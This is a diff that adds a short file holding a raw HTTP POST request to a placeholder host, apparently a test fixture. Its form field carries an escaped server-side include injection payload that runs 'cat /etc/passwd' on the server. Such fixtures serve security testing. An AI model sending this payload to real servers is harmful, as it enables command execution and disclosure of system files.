@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 56
+Connection: close
+
+s=\u003C!--#exec cmd=\u0022cat /etc/passwd\u0022--\u003E
